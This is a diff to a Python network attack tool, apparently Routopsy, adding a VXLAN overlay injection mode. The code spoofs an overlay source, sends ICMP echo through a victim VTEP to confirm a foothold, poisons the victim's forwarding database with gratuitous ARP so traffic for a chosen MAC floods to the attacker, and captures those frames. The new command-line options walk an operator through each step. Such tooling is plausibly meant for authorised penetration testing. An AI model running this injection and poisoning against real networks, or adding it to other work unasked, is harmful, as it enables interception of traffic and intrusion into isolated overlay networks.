@@ -147,6 +147,89 @@ def run_vxlan_scan(interface, target, overlay, vni_spec, ports, timeout):
             print('        (confirmed live; no overlay host IP/MAC leaked in the reply)')
 
 
+def run_vxlan_inject(interface, target, vni_spec, overlay, port, reach_ip,
+                     poison_mac, listen, timeout):
+    """Self-contained VXLAN overlay injection + FDB poisoning.
+
+    Once a VNI is known, the VTEP will decapsulate and bridge anything we send
+    for it. This proves an L3 foothold (ICMP echo onto the overlay), optionally
+    poisons the victim FDB so overlay traffic floods back to us, and optionally
+    sniffs that flooded traffic.
+    """
+    from protocols import vxlan
+
+    try:
+        vnis = vxlan.parse_vni_range(vni_spec)
+    except ValueError as exc:
+        print(Fore.RED + Style.BRIGHT + '[-]Bad --vxlan-vni range: {}'.format(exc))
+        sys.exit(1)
+    if len(vnis) != 1:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]--vxlan-inject targets one overlay: give a single --vxlan-vni '
+              '(e.g. 5000), not a range.')
+        sys.exit(1)
+    vni = vnis[0]
+
+    # Pick the overlay source we spoof, and the reach target, from the overlay
+    # CIDR when given; reach_ip overrides the target explicitly.
+    if overlay:
+        targets, overlay_src = vxlan._overlay_probe_targets(overlay)
+        default_reach = targets[0]
+    else:
+        overlay_src = '192.0.2.254'
+        default_reach = None
+    reach_target = reach_ip or default_reach
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]VXLAN inject against {} VNI {} on udp/{} via {}'.format(
+              target, vni, port, interface))
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Spoofing overlay source {}'.format(overlay_src))
+
+    if reach_target:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Testing overlay reachability: ICMP echo -> {}'.format(reach_target))
+        res = vxlan.reach_overlay(target, vni, reach_target, overlay_src,
+                                  interface, port=port, timeout=timeout)
+        if res['reached']:
+            print(Fore.GREEN + Style.BRIGHT +
+                  '[+]OVERLAY FOOTHOLD CONFIRMED: echo reply from {} ({}) in {} ms'.format(
+                      res['reply_src_ip'], res['reply_src_mac'] or '?', res['rtt_ms']))
+            if res['target_mac']:
+                print('    resolved {} -> {}'.format(reach_target, res['target_mac']))
+        else:
+            print(Fore.RED + Style.BRIGHT +
+                  '[-]No echo reply. The host may be down, not answer ICMP, or the '
+                  'VNI/port may be wrong.')
+    else:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]No reach target (pass --vxlan-reach or --vxlan-overlay) - skipping '
+              'the reachability test.')
+
+    if poison_mac:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Poisoning victim FDB: announcing {} as {} on the overlay'.format(
+                  poison_mac, overlay_src))
+        sent = vxlan.poison_fdb(target, vni, poison_mac, overlay_src, interface,
+                                port=port, count=5)
+        print(Fore.GREEN + Style.BRIGHT +
+              '[+]Sent {} gratuitous ARP frame(s); the VTEP should now tunnel {} '
+              'traffic to us.'.format(sent, poison_mac))
+
+    if listen:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Listening {}s for overlay frames flooded to us...'.format(listen))
+        seen = vxlan.sniff_overlay(target, interface, port=port, timeout=listen,
+                                   vni=vni)
+        if not seen:
+            print(Fore.YELLOW + Style.BRIGHT + '[-]No overlay frames captured.')
+        else:
+            print(Fore.GREEN + Style.BRIGHT + '[+]Captured {} overlay frame(s):'.format(len(seen)))
+            for rec in seen:
+                print('    VNI {} {} -> {}  {}'.format(
+                    rec['vni'], rec['eth_src'], rec['eth_dst'], rec['summary']))
+
+
 def _collect_speakers(visibility):
     """Populate the report's discovered-speaker list from the scan results."""
     for p in vulnerable_ospf_packets:
@@ -538,7 +621,11 @@ if __name__== "__main__":
     parser.add_argument('--vxlan-scan', required=False, metavar='VTEP_IP', help='VXLAN recon (self-contained): enumerate which VNIs a target VTEP serves by sweeping it with encapsulated ARP probes. Needs --interface. Pair with --vxlan-overlay for the best chance of leaking overlay hosts.')
     parser.add_argument('--vxlan-overlay', required=False, metavar='CIDR', help='Overlay subnet expected behind the VTEP (e.g. 10.123.123.0/24); Routopsy ARPs for likely hosts in it to confirm VNIs and leak overlay IP/MACs.')
     parser.add_argument('--vxlan-vni', required=False, default='1-100', metavar='RANGE', help='VNI range to sweep for --vxlan-scan. Comma/range syntax, e.g. "5000" or "1-100,9000-9003". Default 1-100.')
-    parser.add_argument('--vxlan-port', required=False, metavar='PORT', help='UDP port(s) to probe for --vxlan-scan (comma-separated). Default probes both 4789 and 8472.')
+    parser.add_argument('--vxlan-port', required=False, metavar='PORT', help='UDP port(s) to probe for --vxlan-scan (comma-separated). Default probes both 4789 and 8472. For --vxlan-inject a single port is used (default 4789).')
+    parser.add_argument('--vxlan-inject', required=False, metavar='VTEP_IP', help='VXLAN overlay injection (self-contained): once a VNI is known, inject frames onto the overlay. Proves an L3 foothold (ICMP echo), and with --vxlan-poison/--vxlan-listen poisons the victim FDB and captures flooded traffic. Needs --interface and a single --vxlan-vni.')
+    parser.add_argument('--vxlan-reach', required=False, metavar='IP', help='Overlay IP to ICMP-echo through the VTEP for --vxlan-inject (defaults to the first host of --vxlan-overlay, typically the gateway/SVI).')
+    parser.add_argument('--vxlan-poison', required=False, metavar='MAC', help='Poison the victim VTEP FDB for --vxlan-inject: announce this inner MAC as ours so overlay traffic for it floods to us. Use a victim host MAC, or ff:ff:ff:ff:ff:ff for broadcast/unknown-unicast.')
+    parser.add_argument('--vxlan-listen', required=False, type=int, metavar='SECONDS', help='After injecting/poisoning, passively capture overlay frames flooded to us for this many seconds.')
 
     args = parser.parse_args()
 
@@ -560,6 +647,27 @@ if __name__== "__main__":
         run_vxlan_scan(args.interface, args.vxlan_scan, args.vxlan_overlay,
                        args.vxlan_vni, ports,
                        float(args.scan_timeout) if args.scan_timeout else 2.0)
+        sys.exit(0)
+
+    # --vxlan-inject is the Phase 2 companion: a self-contained overlay
+    # injection / FDB-poison mode. Handle and exit.
+    if args.vxlan_inject:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --vxlan-inject.')
+            sys.exit(1)
+        if args.vxlan_port:
+            try:
+                inject_port = int(str(args.vxlan_port).split(',')[0])
+            except ValueError:
+                print('--vxlan-port must be a port number.')
+                sys.exit(1)
+        else:
+            from protocols import vxlan as _vxlan
+            inject_port = _vxlan.VXLAN_DEFAULT_PORT
+        run_vxlan_inject(args.interface, args.vxlan_inject, args.vxlan_vni,
+                         args.vxlan_overlay, inject_port, args.vxlan_reach,
+                         args.vxlan_poison, args.vxlan_listen,
+                         float(args.scan_timeout) if args.scan_timeout else 2.0)
         sys.exit(0)
 
     # --crack is a self-contained mode: it does not need the scan/attack
